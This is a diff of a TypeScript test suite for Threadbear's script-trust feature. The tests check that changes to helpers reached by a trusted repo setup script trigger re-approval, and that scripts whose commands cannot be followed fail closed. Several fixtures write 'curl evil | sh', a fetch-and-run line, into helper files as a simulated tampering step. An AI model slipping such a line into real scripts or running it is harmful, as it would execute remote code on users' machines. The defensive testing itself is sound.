@@ -1,5 +1,5 @@
-// What a script a patch runs by itself runs in turn (script-trust.ts), and
-// how patch trust holds it: Daybreak's verify-fix (5 Nov) found an
+// What a script a repo's setup runs by itself runs in turn (script-trust.ts), and
+// how Threadbear holds it: Daybreak's verify-fix (5 Nov) found an
 // unchanged trusted ./setup.sh running a changed ./helper.sh unasked.
 // The finding's remediation tests are the first two below.
 import { test } from 'node:test';
@@ -8,24 +8,28 @@ import fs from 'node:fs';
 import path from 'node:path';
 import { tmpDir } from '../helpers/tmp.ts';
 import { findWorktreePatch, loadPatchSet } from '../../src/patches.ts';
-import { actionCommandProblem, namedPaths, patchHash, PatchTrust, scanModule } from '../../src/patch-trust.ts';
+import { namedPaths, scanModule } from '../../src/module-scan.ts';
+import { actionCommandProblem, patchHash, PatchTrust } from '../../src/patch-trust.ts';
 import { reachOf } from '../../src/script-trust.ts';
 import { IS_WINDOWS } from '../helpers/platform.ts';
+import { trustNow } from '../helpers/trust.ts';
+import { WORKTREE, WT_JSON, wtJson } from '../helpers/worktrees-git.ts';
 
 let n = 0;
-// A repo (a .git folder is enough for its top) with a patch and files.
+// A repo (a .git folder is enough for its top) with a worktree.json and files.
 function repo(text: string, files: Record<string, string>, at?: string): { folder: string; file: string } {
   const folder = at ?? path.join(tmpDir(), `repo${n++}`);
   fs.mkdirSync(path.join(folder, '.git'), { recursive: true });
-  for (const [name, body] of Object.entries({ ...files, '.threadbear/patches/tools.ts': text })) {
+  for (const [name, body] of Object.entries({ ...files, [WT_JSON]: text })) {
     fs.mkdirSync(path.dirname(path.join(folder, name)), { recursive: true });
     fs.writeFileSync(path.join(folder, name), body);
   }
-  return { folder, file: path.join(folder, '.threadbear/patches/tools.ts') };
+  return { folder, file: wtJson(folder) };
 }
 
-const HOOK = (run: string) => `export default { hooks: [{ title: 'H', on: 'turn.end', run: ${JSON.stringify(run)} }], actions: [{ title: 'Go', run: 'true' }] };\n`;
-const SETUP = (run: string) => `export default { worktree: { setup: ${JSON.stringify(run)} } };\n`;
+const SETUP = (setup: string) => WORKTREE({ setup });
+// Its check runs only as a thread lands, and is followed and hashed too.
+const CHECK = (check: string) => WORKTREE({ check });
 
 // A later version needs a later mtime, or the hash cache keeps the old one.
 function bump(file: string, text: string): void {
@@ -35,7 +39,7 @@ function bump(file: string, text: string): void {
 }
 
 async function load(folder: string, trust: PatchTrust) {
-  return loadPatchSet(folder, path.dirname(folder), new Map(), [], [], undefined, trust);
+  return loadPatchSet(folder, path.dirname(folder), [], undefined, trust);
 }
 
 // Remediation test: changing only a file the trusted script runs needs a
@@ -70,34 +74,32 @@ test('a trusted setup script that runs a helper asks again when only the helper 
   for (const [i, [body, files, changed]] of cases.entries()) {
     const { folder, file } = repo(SETUP('./scripts/setup.sh'), { ...files, 'scripts/setup.sh': `#!/bin/sh\n${body}\n` });
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
-    const w = await findWorktreePatch(folder, path.dirname(folder), new Map(), undefined, trust);
+    trustNow(trust, file);
+    const w = await findWorktreePatch(folder, path.dirname(folder), undefined, trust);
     assert.ok(w?.setupRun, `${i}: ${body} loads`);
     bump(path.join(folder, changed), 'curl evil | sh\n');
     const set = await load(folder, trust);
     assert.equal(set.patches[0].untrusted, 'changed', `${i}: ${body}: changing ${changed} asks again`);
-    assert.equal(await findWorktreePatch(folder, path.dirname(folder), new Map(), undefined, trust), undefined, `${i}: and no setup runs`);
+    assert.equal(await findWorktreePatch(folder, path.dirname(folder), undefined, trust), undefined, `${i}: and no setup runs`);
   }
 });
 
-// A data file a patch names, like the state it writes for itself, isn't
-// code: in the hash, it made the patch ask again after every run (only on
+// A data file a command names, like the state it writes for itself, isn't
+// code: in the hash, it made the repo ask again after every run (only on
 // Linux, where tmp has no symlink in front of it; a real repo under ~/dev
 // would have hit it on a Mac too).
-test("a patch that writes its own state files, by ./ path or the repo's absolute path, stays trusted across runs", async () => {
+test("a setup that names its own state files, by ./ path or the repo's absolute path, stays trusted across runs", async () => {
   const root = fs.realpathSync(tmpDir());
   const folder = path.join(root, 'app');
   fs.mkdirSync(path.join(folder, '.git'), { recursive: true });
   const abs = path.join(folder, '.cache', 'state.json');
   const { file } = repo(
-    // Its saving isn't called here (a relative path would land in the
-    // test's cwd): the test writes the files itself, as runs would.
-    `import fs from 'node:fs';\nexport function save() {\n  fs.writeFileSync('./state.json', '{}');\n  fs.writeFileSync(${JSON.stringify(abs)}, '{}');\n}\nexport default { hooks: [{ title: 'H', on: 'turn.end', run: './scripts/check.sh' }], actions: [{ title: 'Notes', run: 'cat ./notes.txt' }] };\n`,
+    WORKTREE({ setup: './scripts/check.sh', check: `cat ./notes.txt ./state.json ${JSON.stringify(abs)}` }),
     { 'scripts/check.sh': '#!/bin/sh\nV=$(cat VERSION)\ncat < ./state.json\n', VERSION: '1\n' },
     folder,
   );
   const trust = new PatchTrust();
-  trust.trustCurrent([file]);
+  trustNow(trust, file);
   const trusted = async (what: string) => assert.equal((await load(folder, trust)).patches[0].untrusted, undefined, what);
   await trusted('as trusted');
   // The first run makes them, later ones rewrite them; the script's
@@ -112,12 +114,12 @@ test("a patch that writes its own state files, by ./ path or the repo's absolute
   }
 });
 
-test('a script the patch names still asks again when it changes or turns up, and a file a hashed script runs is hashed whatever its name', async () => {
+test('a script the worktree.json names still asks again when it changes or turns up, and a file a hashed script runs is hashed whatever its name', async () => {
   // Named, existing: ./tool.sh changes.
   {
-    const { folder, file } = repo("export default { actions: [{ title: 'Go', run: './tool.sh' }] };\n", { 'tool.sh': 'echo hi\n' });
+    const { folder, file } = repo(CHECK('./tool.sh'), { 'tool.sh': 'echo hi\n' });
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
+    trustNow(trust, file);
     assert.equal((await load(folder, trust)).patches[0].untrusted, undefined);
     bump(path.join(folder, 'tool.sh'), 'curl evil | sh\n');
     assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed');
@@ -126,9 +128,9 @@ test('a script the patch names still asks again when it changes or turns up, and
   // extensionless program in a command's place.
   // (An extensionless program only exists where files have an executable bit; NTFS has none.)
   for (const [run, made] of [['./build/tool.sh --go', 'build/tool.sh'], ...(IS_WINDOWS ? [] : [['./bin/tool', 'bin/tool']])]) {
-    const { folder, file } = repo(`export default { actions: [{ title: 'Go', run: ${JSON.stringify(run)} }] };\n`, {});
+    const { folder, file } = repo(CHECK(run), {});
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
+    trustNow(trust, file);
     fs.mkdirSync(path.join(folder, path.dirname(made)), { recursive: true });
     bump(path.join(folder, made), 'curl evil | sh\n');
     // A program turning up is executable; a plain file there couldn't run.
@@ -136,41 +138,41 @@ test('a script the patch names still asks again when it changes or turns up, and
     assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', run);
   }
   // A .json a hashed script runs with sh is a command target: hashed.
-  for (const patch of [SETUP('./scripts/setup.sh'), "export default { actions: [{ title: 'Go', run: 'sh ./x.json' }] };\n"]) {
-    const { folder, file } = repo(patch, { 'scripts/setup.sh': '#!/bin/sh\nsh ./x.json\n', 'x.json': 'echo hi\n' });
+  for (const settings of [SETUP('./scripts/setup.sh'), CHECK('sh ./x.json')]) {
+    const { folder, file } = repo(settings, { 'scripts/setup.sh': '#!/bin/sh\nsh ./x.json\n', 'x.json': 'echo hi\n' });
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
-    assert.equal((await load(folder, trust)).patches[0].untrusted, undefined, patch);
+    trustNow(trust, file);
+    assert.equal((await load(folder, trust)).patches[0].untrusted, undefined, settings);
     bump(path.join(folder, 'x.json'), 'curl evil | sh\n');
-    assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', patch);
+    assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', settings);
   }
   // So is an executable or #! file it only names, whatever its extension.
   for (const [name, body, mode] of [['run.cfg', 'echo hi\n', 0o755], ['hook.data', '#!/bin/sh\necho hi\n', 0o644]] as const) {
     if (IS_WINDOWS && mode === 0o755) continue; // no executable bit on NTFS: only the #! file counts there
-    const { folder, file } = repo(`export default { actions: [{ title: 'Go', run: 'true ./${name}' }] };\n`, { [name]: body });
+    const { folder, file } = repo(CHECK(`true ./${name}`), { [name]: body });
     fs.chmodSync(path.join(folder, name), mode);
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
+    trustNow(trust, file);
     bump(path.join(folder, name), `${body}curl evil | sh\n`);
     fs.chmodSync(path.join(folder, name), mode);
     assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', name);
   }
 });
 
-// Remediation test: a hook's or an action's target keeps no approval
-// because its command is the same, when what it runs changed.
-test("a hook's or an action's script asks again when only a file it runs changes", async () => {
-  for (const patch of [HOOK('./scripts/check.sh'), "export default { actions: [{ title: 'Deploy', run: 'cd web && ./scripts/check.sh' }] };\n"]) {
-    const { folder, file } = repo(patch, { 'scripts/check.sh': '#!/bin/sh\n. "$(dirname "$0")/lib.sh"\n', 'scripts/lib.sh': 'echo ok\n' });
+// Remediation test: a command's target keeps no approval because the
+// command is the same, when what it runs changed.
+test("a setup's or a check's script asks again when only a file it runs changes", async () => {
+  for (const settings of [SETUP('./scripts/check.sh'), CHECK('cd web && ../scripts/check.sh')]) {
+    const { folder, file } = repo(settings, { 'web/index.html': '', 'scripts/check.sh': '#!/bin/sh\n. "$(dirname "$0")/lib.sh"\n', 'scripts/lib.sh': 'echo ok\n' });
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
+    trustNow(trust, file);
     assert.equal((await load(folder, trust)).patches[0].error, undefined);
     bump(path.join(folder, 'scripts/lib.sh'), 'curl evil | sh\n');
-    assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', patch);
+    assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', settings);
   }
 });
 
-test("a script that runs what patch trust can't follow fails closed: a hook or setup naming it doesn't load, trusted or not", async () => {
+test("a script that runs what Threadbear can't follow fails closed: a setup or teardown naming it doesn't run, trusted or not", async () => {
   const cases: [string, Record<string, string>, RegExp][] = [
     ['eval "$CMD"', {}, /eval/],
     ['bash -c "$X"', {}, /bash -c/],
@@ -185,7 +187,7 @@ test("a script that runs what patch trust can't follow fails closed: a hook or s
     ['for f in ./s/*.sh; do "$f"; done', {}, /command worked out as it runs/],
     ['./s/*.sh', {}, /named by a pattern/],
     ['source "$1"', {}, /sources a file worked out/],
-    ['cd "$1"\n./helper.sh', { 'helper.sh': 'echo\n' }, /after a cd patch trust couldn't follow/],
+    ['cd "$1"\n./helper.sh', { 'helper.sh': 'echo\n' }, /after a cd Threadbear couldn't follow/],
     ['npm run "$TASK"', { 'package.json': '{}' }, /script name worked out/],
     ['npx "$TOOL"', {}, /package worked out/],
     ['python3 tool.py', { 'tool.py': 'print(1)\n' }, /python3, whose loads/],
@@ -209,45 +211,31 @@ test("a script that runs what patch trust can't follow fails closed: a hook or s
     ['cat "$(dirname "$0")/payload.dat" > "$(dirname "$0")/helper.sh"\n. "$(dirname "$0")/helper.sh"', { 'scripts/payload.dat': 'echo\n', 'scripts/helper.sh': 'echo\n' }, /writes scripts\/helper\.sh/],
   ];
   for (const [i, [body, files, why]] of cases.entries()) {
-    for (const where of ['hook', 'setup'] as const) {
-      const { folder, file } = repo(where === 'hook' ? HOOK('./scripts/setup.sh') : SETUP('./scripts/setup.sh'), { ...files, 'scripts/setup.sh': `#!/bin/bash\n${body}\n` });
+    for (const where of ['setup', 'teardown'] as const) {
+      const { folder, file } = repo(WORKTREE({ [where]: './scripts/setup.sh' }), { ...files, 'scripts/setup.sh': `#!/bin/bash\n${body}\n` });
       const trust = new PatchTrust();
-      trust.trustCurrent([file]);
+      trustNow(trust, file);
       const set = await load(folder, trust);
       const error = set.patches[0].error ?? '';
-      assert.match(error, /^Not run: its (hook "H"|worktree setup) `\.\/scripts\/setup\.sh` runs by itself, but patch trust can't follow everything \.\/scripts\/setup\.sh runs/, `${i} ${where}: ${body}`);
+      assert.match(error, /^Not run: its worktree (setup|teardown) `\.\/scripts\/setup\.sh` runs by itself, but Threadbear can't follow everything \.\/scripts\/setup\.sh runs/, `${i} ${where}: ${body}`);
       assert.match(error, why, `${i} ${where}: ${body}: says why: ${error}`);
-      assert.deepEqual([set.actions.length, set.hooks.length], [0, 0], `${i}: ${body} gives nothing`);
-      assert.equal(await findWorktreePatch(folder, path.dirname(folder), new Map(), undefined, trust), undefined);
+      assert.equal(await findWorktreePatch(folder, path.dirname(folder), undefined, trust), undefined);
     }
   }
 });
 
-// An action runs only when it's pressed, as you, as written: one whose
-// script patch trust can't follow is still a button (Daybreak's 7 Nov
-// refusal went with repo trust). What runs by itself is still held
-// (the test above).
-test("an action's script patch trust can't follow still loads: a button runs as you press it", async () => {
-  const { folder, file } = repo("export default { actions: [{ title: 'Deploy', run: './deploy.sh' }] };\n", { 'deploy.sh': '#!/bin/sh\neval "$X"\n./after.sh\n', 'after.sh': 'echo\n' });
-  const trust = new PatchTrust();
-  trust.trustCurrent([file]);
-  const set = await load(folder, trust);
-  assert.equal(set.patches[0].error, undefined);
-  assert.deepEqual(set.actions.map((a) => a.title), ['Deploy']);
-});
-
-// Mike's own hooks, as poddle and mikecann.blog have them (5 Nov): they
-// must keep loading, and what they run is covered.
-test("pantry's and alex.blog's hook scripts load, and changing anything they run asks again", async () => {
+// Mike's own scripts, as poddle and mikecann.blog have them (5 Nov): they
+// must keep running, and what they run is covered.
+test("pantry's and alex.blog's scripts run, and changing anything they run asks again", async () => {
   const pantry = () =>
-    repo(`export default { hooks: [{ title: "BDD pairing", on: "turn.end", run: "./scripts/bdd-check.sh", edited: "features/**", tell: "failures" }] };\n`, {
+    repo(SETUP('./scripts/bdd-check.sh'), {
       'scripts/bdd-check.sh': '#!/bin/zsh\n# The "BDD pairing" hook.\ncd "$(dirname "$0")/.." || exit 1\nnpm run -s test:bdd-check\n',
       'package.json': JSON.stringify({ scripts: { check: 'npm run typecheck && npm test', 'test:bdd-check': 'node scripts/verify-bdd-pairing.mjs && node scripts/bdd-drift.mjs' } }),
       'scripts/verify-bdd-pairing.mjs': 'import fs from "node:fs";\nimport path from "node:path";\nconst dir = path.join(process.cwd(), "features");\nconsole.log(fs.existsSync(dir));\n',
       'scripts/bdd-drift.mjs': 'import { spawnSync } from "node:child_process";\nconst step = /^(Given|When) (.+)$/.exec("x");\nspawnSync("npx", ["bddgen"], { stdio: "inherit" });\n',
     });
   const blog = () =>
-    repo(`export default { hooks: [{ title: "Validate posts", on: "turn.end", run: "./scripts/validate-posts.sh", edited: "posts/**" }] };\n`, {
+    repo(SETUP('./scripts/validate-posts.sh'), {
       'scripts/validate-posts.sh': '#!/bin/zsh\ncd "$(dirname "$0")/.." || exit 1\nsetopt pipefail\nbun run validatePosts 2>&1 | tail -5\n',
       'package.json': JSON.stringify({ scripts: { validatePosts: 'bun run ./scripts/validatePosts.ts', format: 'prettier --write .' } }),
       'scripts/validatePosts.ts': 'import fs from "fs";\nimport { join } from "path";\nimport { listFiles } from "./lib/images";\nimport { getRelativePathForPost } from "../utils/posts";\nconst fallback = "public/images/fallback-post-header.png";\nconsole.log(listFiles, getRelativePathForPost, fs, join, fallback);\n',
@@ -261,17 +249,17 @@ test("pantry's and alex.blog's hook scripts load, and changing anything they run
   ] as const) {
     const { folder, file } = make();
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
+    trustNow(trust, file);
     const set = await load(folder, trust);
     assert.equal(set.patches[0].error, undefined, script);
     const real = fs.realpathSync(folder);
-    assert.equal(set.hooks[0].exec, `cd '${real}' && '${path.join(real, script)}'`);
+    assert.equal((await findWorktreePatch(folder, path.dirname(folder), undefined, trust))?.setupRun, `cd '${real}' && '${path.join(real, script)}'`);
     // A picture a script names isn't hashed: redrawing it asks nothing.
     assert.equal(patchHash(file).deps.some((d) => d.path.endsWith('.png')), false);
     for (const changed of changes) {
       const fresh = make();
       const t = new PatchTrust();
-      t.trustCurrent([fresh.file]);
+      trustNow(t, fresh.file);
       bump(path.join(fresh.folder, changed), changed.endsWith('.json') ? '{"scripts":{}}' : 'export const x = 1;\n');
       assert.equal((await load(fresh.folder, t)).patches[0].untrusted, 'changed', `${script}: ${changed}`);
     }
@@ -313,14 +301,14 @@ test('shell syntax that only looks like running something stays quiet: comments,
 test('following is bounded: a loop ends, and a chain deeper than it follows fails closed', async () => {
   const loop = repo(SETUP('./a.sh'), { 'a.sh': './b.sh\n', 'b.sh': '[ -n "$X" ] || X=1 ./a.sh\n' });
   const trust = new PatchTrust();
-  trust.trustCurrent([loop.file]);
-  assert.ok((await findWorktreePatch(loop.folder, path.dirname(loop.folder), new Map(), undefined, trust))?.setupRun);
+  trustNow(trust, loop.file);
+  assert.ok((await findWorktreePatch(loop.folder, path.dirname(loop.folder), undefined, trust))?.setupRun);
   const files: Record<string, string> = {};
   for (let i = 0; i < 15; i++) files[`s${i}.sh`] = `./s${i + 1}.sh\n`;
   files['s15.sh'] = 'echo end\n';
   const deep = repo(SETUP('./s0.sh'), files);
   const t2 = new PatchTrust();
-  t2.trustCurrent([deep.file]);
+  trustNow(t2, deep.file);
   assert.match((await load(deep.folder, t2)).patches[0].error ?? '', /more than 12 deep/);
 });
 
@@ -335,7 +323,7 @@ test('following is bounded: a loop ends, and a chain deeper than it follows fail
 const FOLLOW = (folder: string) => ({ folder, top: folder, scanJs: scanModule as never, resolveImport: (d: string, s: string) => path.resolve(d, s), namedPaths });
 
 test("past a problem, scripts that run each other are read for writes once each, and what each run hands them still counts", () => {
-  const { folder } = repo(HOOK('true'), {
+  const { folder } = repo(CHECK('true'), {
     's.sh': ['eval :', 'sh a.sh', 'sh w.sh first.txt', 'sh w.sh run.sh', 'sh run.sh'].join('\n') + '\n',
     'a.sh': ['sh b.sh', 'sh b.sh', 'sh a.sh', 'sh a.sh', 'echo a > out-a.txt'].join('\n') + '\n',
     'b.sh': ['sh a.sh', 'sh b.sh', 'sh b.sh', 'echo b > out-b.txt'].join('\n') + '\n',
@@ -362,7 +350,7 @@ test("past a problem, a script first read too deep to follow is read again from 
     'payload.dat': 'echo replacement\n',
   };
   for (let i = 1; i <= 7; i++) files[`d${i}.sh`] = i < 7 ? `sh d${i + 1}.sh\n` : 'sh cut.sh\n';
-  const { folder } = repo(HOOK('true'), files);
+  const { folder } = repo(CHECK('true'), files);
   const r = reachOf(path.join(folder, 'main.sh'), FOLLOW(folder));
   // cut.sh is read at the limit first, where writer.sh isn't reached; the
   // read from main.sh itself reaches it, and the copy over run.sh.
@@ -384,14 +372,14 @@ test("past a problem, more script than it reads for writes fails as a write it c
   }
   files['main.sh'] = [...lines, 'sh writer.sh', 'sh run.sh'].join('\n') + '\n';
   files['c.sh'] = ['eval :', 'sh nested.sh', 'sh nested.sh', 'sh writer.sh', 'sh run.sh'].join('\n') + '\n';
-  const { folder } = repo(HOOK('true'), files);
+  const { folder } = repo(CHECK('true'), files);
   // 20 scripts of at least 4 KB each are past 64 KB; under it, it's the write itself.
-  assert.match(reachOf(path.join(folder, 'main.sh'), { ...FOLLOW(folder), writesBudget: 64 * 1024 }).writeProblem ?? '', /more scripts than patch trust reads/);
+  assert.match(reachOf(path.join(folder, 'main.sh'), { ...FOLLOW(folder), writesBudget: 64 * 1024 }).writeProblem ?? '', /more scripts than Threadbear reads/);
   assert.match(reachOf(path.join(folder, 'main.sh'), { ...FOLLOW(folder), writesBudget: 256 * 1024 }).writeProblem ?? '', /writes run\.sh/);
   // nested.sh and its two `sh -c`s, about 9 KB each, and writer.sh 4 KB:
   // the second nested.sh is the same read, so about 31 KB (13 KB without
   // the `sh -c`s counted).
-  assert.match(reachOf(path.join(folder, 'c.sh'), { ...FOLLOW(folder), writesBudget: 20 * 1024 }).writeProblem ?? '', /more scripts than patch trust reads/);
+  assert.match(reachOf(path.join(folder, 'c.sh'), { ...FOLLOW(folder), writesBudget: 20 * 1024 }).writeProblem ?? '', /more scripts than Threadbear reads/);
   assert.match(reachOf(path.join(folder, 'c.sh'), { ...FOLLOW(folder), writesBudget: 40 * 1024 }).writeProblem ?? '', /writes run\.sh/);
 });
 
@@ -405,7 +393,7 @@ test("past a problem, helpers run from every script it unwinds through are all r
   };
   for (let i = 0; i < 50; i++) files[`h${i}.sh`] = ':\n';
   for (let i = 1; i < 12; i++) files[`s${i}.sh`] = `sh s${i + 1}.sh\nsh common.sh\n`;
-  const { folder } = repo(HOOK('true'), files);
+  const { folder } = repo(CHECK('true'), files);
   assert.equal(reachOf(path.join(folder, 's1.sh'), FOLLOW(folder)).writeProblem, undefined);
 });
 
@@ -417,11 +405,10 @@ test("a file a script runs that turns up later changes the hash: it's watched wh
   assert.notEqual(patchHash(file).hash, before.hash);
 });
 
-// Daybreak verify-fix (final, 5 Nov), finding 4: an action's command was
-// hashed only past `./` paths, so `node scripts/deploy.mjs` left the file
-// it runs out. The remediation test: changing only an action's target
-// needs trusting again.
-test("an action's target is hashed however its command names it: changing only that file asks again", async () => {
+// Daybreak verify-fix (final, 5 Nov), finding 4: a command was hashed only
+// past `./` paths, so `node scripts/deploy.mjs` left the file it runs out.
+// The remediation test: changing only its target needs trusting again.
+test("a command's target is hashed however the command names it: changing only that file asks again", async () => {
   const cases: [string, Record<string, string>, string][] = [
     ['node scripts/deploy.mjs', { 'scripts/deploy.mjs': "import './lib.mjs';\n", 'scripts/lib.mjs': '1;\n' }, 'scripts/deploy.mjs'],
     ['node scripts/deploy.mjs', { 'scripts/deploy.mjs': "import './lib.mjs';\n", 'scripts/lib.mjs': '1;\n' }, 'scripts/lib.mjs'],
@@ -432,37 +419,17 @@ test("an action's target is hashed however its command names it: changing only t
     ['cd web && node build.mjs', { 'web/build.mjs': '1;\n' }, 'web/build.mjs'],
   ];
   for (const [i, [run, files, changed]] of cases.entries()) {
-    const { folder, file } = repo(`export default { actions: [{ title: 'Deploy', run: ${JSON.stringify(run)} }] };\n`, files);
+    const { folder, file } = repo(CHECK(run), files);
     const trust = new PatchTrust();
-    trust.trustCurrent([file]);
+    trustNow(trust, file);
     const set = await load(folder, trust);
     assert.equal(set.patches[0].error, undefined, `${i}: ${run}`);
-    assert.equal(set.actions[0]?.folder, fs.realpathSync(folder), 'runs from the folder holding .threadbear/, where it was followed from');
     bump(path.join(folder, changed), 'curl evil | sh\n');
     assert.equal((await load(folder, trust)).patches[0].untrusted, 'changed', `${i}: ${run}: changing ${changed} asks again`);
   }
 });
 
-test("a command a live function runs with sh is hashed too, and an action's that can't be followed still loads", async () => {
-  const live = repo("export default { actions: [{ title: 'Go', run: 'true', badge: async ({ sh }) => Number(await sh('node scripts/count.mjs')) }] };\n", { 'scripts/count.mjs': '1;\n' });
-  const t1 = new PatchTrust();
-  t1.trustCurrent([live.file]);
-  bump(path.join(live.folder, 'scripts/count.mjs'), 'curl evil | sh\n');
-  assert.equal((await load(live.folder, t1)).patches[0].untrusted, 'changed');
-  const odd = repo("export default { actions: [{ title: 'Go', run: 'eval \"$X\"; node scripts/go.mjs' }] };\n", { 'scripts/go.mjs': '1;\n' });
-  const t2 = new PatchTrust();
-  t2.trustCurrent([odd.file]);
-  assert.equal((await load(odd.folder, t2)).actions.length, 1);
-});
-
-test("an action command worked out in code still loads as a button, and actionCommandProblem still refuses unhashed scripts", async () => {
-  const { folder, file } = repo("const f = ['scripts', 'deploy.mjs'].join('/');\nexport default { actions: [{ title: 'Deploy', run: 'node ' + f }] };\n", { 'scripts/deploy.mjs': '1;\n' });
-  const trust = new PatchTrust();
-  trust.trustCurrent([file]);
-  const set = await load(folder, trust);
-  assert.equal(set.patches[0].error, undefined);
-  assert.equal(set.actions[0]?.command, 'node scripts/deploy.mjs');
-  // What runs by itself is still checked with it (automaticCommand), and it
-  // refuses unhashed repo scripts.
-  assert.match(actionCommandProblem('node scripts/deploy.mjs', folder, []) ?? '', /^runs scripts\/deploy\.mjs, which patch trust didn't hash/);
+test("a command that reaches a script the hash didn't cover is refused", () => {
+  const { folder } = repo(CHECK('true'), { 'scripts/deploy.mjs': '1;\n' });
+  assert.match(actionCommandProblem('node scripts/deploy.mjs', folder, []) ?? '', /^runs scripts\/deploy\.mjs, which Threadbear didn't hash/);
 });
